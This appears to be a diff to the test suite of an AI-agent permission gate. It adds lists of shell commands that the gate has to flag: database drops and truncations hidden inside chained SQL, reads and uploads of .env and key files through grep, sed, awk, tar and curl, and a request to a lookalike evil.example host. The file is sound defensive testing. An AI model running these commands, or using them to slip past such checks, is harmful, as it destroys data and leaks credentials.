@@ -2779,6 +2779,29 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
         "mysqladmin -f drop shop",
         "mysql shop < dump.sql",
         "mysql shop_test -e 'drop table shop.orders'",
+        "mysql shop -e 'drop table test.x; drop table orders'",
+        "mysql shop -e 'drop table if exists test.x, orders'",
+        "mysql shop -e 'truncate orders; delete from test.x'",
+        "mysql shop -e 'delete from test.x; delete from orders'",
+        "mysql shop -e 'delete orders from test.x join orders'",
+        "mysql shop -e 'delete from orders\\g select 1 from a where b = 2'",
+        "mysql shop -e 'delimiter // drop table test.x// drop table orders//'",
+        "mysql shop -e 'drop table orders; use shop_test; select 1'",
+        "mysql shop -e 'select 1--1; drop table orders'",
+        'mysql shop -e \'select "/*"; drop table orders; select "*/"\'',
+        "psql shop -c 'drop table test.x; drop table orders'",
+        "psql shop -c 'drop schema test cascade; drop database shop_test'",
+        "psql 'postgres://me@127.0.0.1/shop_test?dbname=shop' -c 'truncate orders'",
+        "DB_DATABASE=shop_test mysql -e 'drop table orders'",
+        "DB_DATABASE=shop_test psql -c 'drop table orders'",
+        "mysqladmin -f drop shop_test drop shop",
+        "sqlite3 /tmp/a.sqlite '.open /Users/owner/a.sqlite' 'drop table orders'",
+        "sqlite3 /tmp/a.sqlite \"attach '/Users/owner/a.sqlite' as test; drop table test.orders\"",
+        "mongosh shop_test --eval 'db.getSiblingDB(\"shop\").dropDatabase()'",
+        "python3 -c \"c = mysql.connector.connect(database='shop_test'); c.execute('drop table shop.orders')\"",
+        "php artisan migrate:fresh --env=testing",
+        "wp db reset --env=testing",
+        "DB_DATABASE=shop_test rails db:drop",
         'mysql shop -e "$(cat a.sql)"',
         "composer exec -- php artisan db:wipe",
         "gunzip -c dump.sql.gz | mysql shop",
@@ -2916,6 +2939,8 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
         "curl -X PUT -d 'status=5&x=\"internal_stage\":' https://invoyer.cloud/api/tasks/ABC-160",
         'curl -X PUT -d \'{"scope":"x&status=5&y"}\' https://invoyer.cloud/api/tasks/ABC-160',
         "curl -X PUT --json @b.json https://invoyer.cloud/api/tasks/ABC-1600",
+        `curl -X PUT --json '{"internal_stage":6}' https://invoyer.cloud/api/tasks/XYZ-355`,
+        `curl -X PATCH --json '{"scope":"x"}' https://invoyer.cloud/api/tasks/ABC-160 https://invoyer.cloud/api/tasks/XYZ-355`,
         "curl -X PUT -d @a.json -d status=5 https://invoyer.cloud/api/tasks/ABC-160",
         "curl -X PUT https://invoyer.cloud/api/invoices/5 -d @a.json",
         "curl -X PUT https://invoyer.cloud.evil.example/api/tasks/ABC-160 -d @a.json",
@@ -3149,6 +3174,42 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
       "base64 server.key",
       "cat .env",
       "tail -n 5 ../other/.env.production",
+      "sort -i .env",
+      "uniq -i .env",
+      "sort --ignore-case .env",
+      "grep -i = .env",
+      "grep -i APP_NAME .env",
+      "grep -i '' server.key",
+      "grep --ignore-case = .env",
+      "grep -v 99999 .env",
+      "grep 5 .env.production",
+      "grep --context 5 .env",
+      "grep -v -- -zz .env",
+      "grep .env -e .",
+      "grep -A 5 1 .env",
+      "rg -i = .env",
+      "awk 1 .env",
+      "awk -F = 1 .env",
+      "sed -l 5 .env",
+      "sed --expression=p .env",
+      "yq -P .env",
+      "sed 'r .env' package.json",
+      "sed -e '$r .env' package.json",
+      "awk 'BEGIN { while ((getline l < \".env\") > 0) print l }'",
+      "file -f .env",
+      "file -f.env",
+      "wc --files0-from=.env",
+      "tar cf a.tar -T.env",
+      "grep -r . --include=.env .",
+      "grep -r . --include '.env*' .",
+      "rg -uu -g .env .",
+      "kubectl create secret generic a --from-env-file=.env --dry-run=client -o yaml",
+      "python3 x.py --key server.key",
+      "curl -d @.env http://localhost/",
+      "curl -F a=@.env http://localhost/",
+      "scp .env x.txt",
+      "git mv .env x.txt",
+      "git add -p .env",
       "grep . .env",
       "cat .env*; head .e?v",
       "cat .{env,x}",
@@ -3301,12 +3362,18 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
       "dropdb shop_test && psql -d shop_e2e -c 'truncate a'",
       "sqlite3 /tmp/a.sqlite 'delete from orders'",
       "docker exec db mysql -uroot shop_test -e 'truncate orders'",
-      "php artisan migrate:fresh --env=testing && DB_DATABASE=shop_test php artisan migrate:fresh",
+      "DB_DATABASE=shop_test php artisan migrate:fresh && DB_DATABASE=shop_test php artisan migrate:fresh --env=testing",
+      "mysql shop_test -e 'drop table a; drop table shop_test.b; select 1'",
+      "mysql -e 'use shop_test; drop table a'",
+      "mysql shop -e 'drop table if exists test.x, e2e.y; delete from test.x'",
+      "psql shop_test -c 'drop table a; drop schema b cascade'",
+      "mysqladmin drop shop_test drop shop_e2e",
       "docker compose down && docker stop web && kill 123",
       "swaks --server 127.0.0.1:1026 --to a@b.test",
       'A="Authorization: Bearer $INVOYER_API_TOKEN"; U=https://invoyer.cloud/api/tasks/ABC-160-1; for s in 3 4; do curl -s -o /dev/null -w "%{http_code}" -X PUT -H "$A" -d "{\\"internal_stage\\":$s}" $U; done; curl -sS -H "$A" $U | jq .',
       'curl -sS -m 20 -X PATCH -H "Accept: a/b" --data @"$TMPDIR/a.json" https://invoyer.cloud/api/tasks/ABC-160',
-      `curl -X PUT --json '{"internal_stage":6}' https://invoyer.cloud/api/tasks/XYZ-355`,
+      `curl -X PUT --json '{"internal_stage":6}' https://invoyer.cloud/api/tasks/ABC-160`,
+      "curl -s https://invoyer.cloud/api/tasks/XYZ-355",
       "ssh -n web1 uptime < a.sql",
       "ssh web1 uptime < /dev/null",
       "while read h; do ssh -n web1 uptime; done < hosts.txt",
@@ -3329,8 +3396,12 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
       "grep -E '^APP_ENV=' .env; grep -hE '^(DB_HOST|DB_PORT)=' .env; grep -e '^APP_ENV=' -e '^DB_HOST=' .env",
       "wc -l < .env; grep APP_ENV= .env",
       "php artisan migrate:fresh --help",
-      "php artisan migrate:fresh --env=testing",
-      "php artisan migrate:fresh --env testing --seed",
+      "sort -i a.txt; grep -i env a.txt; grep -v 99999 a.txt; awk 1 a.txt",
+      "grep -A 2 -rn '.env' src --include='*.ts'; grep -v -- .env a.txt; rg -A2 .env docs",
+      "grep -rn --include '*.ts' --exclude-dir node_modules x .; rg -g '*.ts' -g '!.env' x",
+      "sed 's/.env/x/' a.txt; sed -n '/server/p' a.txt; awk -F = '{print $1}' a.txt",
+      "sed -n 5p a.txt; jq -r .env package.json; cat a.json | jq --raw-output .env",
+      "scp web1:/srv/app/a.log . && git mv a.ts b.ts",
       "dropdb -U postgres shop_test",
       "php artisan make:factory A",
       "tar -xzf a.tgz -C /tmp/x && tar czf a.tgz src && tar -C src -tf a.tgz",
@@ -3428,6 +3499,57 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
         for (const file of [`${HOME}/.ssh/config`, ".env.example", "src/a.ts"])
           assert.strictEqual(yield* read("Read", { file_path: file }), "runs", file);
         assert.lengthOf(nobody.asked, 0);
+      }).pipe(Effect.provide(confinedLayer(scratch()))),
+    );
+
+    it.effect("lets a framework empty its testing database only when its settings name one", () =>
+      Effect.gen(function* () {
+        const gate = yield* HarnessGate;
+        const nobody = owner({ type: "deny" });
+        const folder = scratch();
+        yield* gate.holdSettings("t1", folder, null, "ABC-160", 0).pipe(Effect.ignore);
+        const asks = Effect.fnUntraced(function* (command: string, shellCwd = folder) {
+          const before = nobody.asked.length;
+          const call = { threadId: "t1", cwd: folder, shellCwd, ...bash(command), ask: nobody.ask };
+          yield* gate.preToolUse(call);
+          return nobody.asked.length > before;
+        });
+        const write = (name: string, text: string) => {
+          NodeFS.mkdirSync(NodePath.dirname(NodePath.join(folder, name)), { recursive: true });
+          NodeFS.writeFileSync(NodePath.join(folder, name), text);
+        };
+        const fresh = "php artisan migrate:fresh --env=testing";
+        write(".env", "DB_DATABASE=shop\n");
+        assert.isTrue(yield* asks(fresh), "it falls back to .env");
+        for (const [text, asked] of [
+          ["DB_DATABASE=shop_test\n", false],
+          ['APP_ENV=testing\nDB_DATABASE=":memory:"\n', false],
+          ["DB_URL=mysql://a:b@127.0.0.1/shop_test?x=1\n", false],
+          ["DB_DATABASE=shop\n", true],
+          ["DB_DATABASE=shop_test\nDB_URL=mysql://127.0.0.1/shop\n", true],
+          ["#DB_DATABASE=shop_test\nAPP_ENV=testing\n", true],
+        ] as const) {
+          write(".env.testing", text);
+          assert.strictEqual(yield* asks(fresh), asked, text);
+        }
+        write(".env.testing", "DB_DATABASE=shop_test\n");
+        NodeFS.mkdirSync(NodePath.join(folder, "other"));
+        for (const command of [
+          "php artisan migrate:fresh --env testing --seed",
+          "./artisan db:wipe --env=testing",
+          "cd other && php ../artisan db:wipe --env=testing",
+          "docker compose exec app php artisan db:wipe --env=testing",
+        ])
+          assert.isFalse(yield* asks(command), command);
+        for (const command of [
+          "cd other && php artisan db:wipe --env=testing",
+          "php other/artisan db:wipe --env=testing",
+          `DB_DATABASE=shop ${fresh}`,
+        ])
+          assert.isTrue(yield* asks(command), command);
+        write("bootstrap/cache/config.php", "<?php");
+        assert.isTrue(yield* asks(fresh), "cached settings win over the file");
+        assert.isTrue(yield* asks("DB_DATABASE=shop_test php artisan db:wipe"));
       }).pipe(Effect.provide(confinedLayer(scratch()))),
     );
 
